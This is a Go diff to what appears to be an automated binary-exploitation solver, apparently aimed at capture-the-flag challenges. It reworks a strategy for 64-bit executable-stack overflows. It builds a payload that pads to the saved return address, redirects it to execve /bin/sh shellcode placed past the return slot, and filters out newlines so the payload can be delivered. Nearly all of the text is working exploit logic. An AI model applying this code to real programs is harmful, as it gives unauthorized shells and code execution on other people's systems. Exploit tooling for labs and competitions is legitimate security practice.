@@ -206,18 +206,32 @@ func pickStackLeak(leaks []uint64) (uint64, bool) {
 	return best, ok
 }
 
+// shellcodePayload lays shellcode after the return-address slot at off, with the
+// slot pointing at it. The shellcode runs a push-based execve stub, and push
+// writes below rsp; placing it at the buffer start would let it overwrite the
+// instructions it is still executing, so it goes past the return slot instead.
+func shellcodePayload(buf uint64, off int) ([]byte, bool) {
+	payload := make([]byte, 0, off+8+len(execveBinSh))
+	for len(payload) < off {
+		payload = append(payload, 'A')
+	}
+	payload = append(payload, qword(buf+uint64(off+8))...)
+	payload = append(payload, execveBinSh...)
+	if bytes.IndexByte(payload, '\n') >= 0 {
+		return nil, false
+	}
+	return payload, true
+}
+
 // shellcodeStrategy solves an executable-stack overflow that leaks its buffer
-// address: it writes shellcode at the buffer, pads to the return address, and
-// overwrites it with the leaked buffer address so the shellcode runs.
+// address: it pads to the return address, points it at shellcode placed after
+// the slot, and the shellcode runs.
 func (s *solver) shellcodeStrategy(ctx context.Context) (bool, error) {
 	bin := s.report.Binary
 	if bin.Bits != 64 || bin.Protections["nx"].Status != "disabled" {
 		return false, nil // executable stack only
 	}
 	for _, off := range leakOffsets() {
-		if off < len(execveBinSh) {
-			continue
-		}
 		if err := ctx.Err(); err != nil {
 			return false, err
 		}
@@ -226,16 +240,11 @@ func (s *solver) shellcodeStrategy(ctx context.Context) (bool, error) {
 			if !ok {
 				return nil, "", false
 			}
-			payload := make([]byte, 0, off+8)
-			payload = append(payload, execveBinSh...)
-			for len(payload) < off {
-				payload = append(payload, 'A')
-			}
-			payload = append(payload, qword(buf)...)
-			if bytes.IndexByte(payload, '\n') >= 0 {
+			payload, ok := shellcodePayload(buf, off)
+			if !ok {
 				return nil, "", false
 			}
-			return payload, fmt.Sprintf("shellcode@%#x padding=%d", buf, off), true
+			return payload, fmt.Sprintf("shellcode@%#x padding=%d", buf+uint64(off+8), off), true
 		})
 		if err != nil || done {
 			return done, err
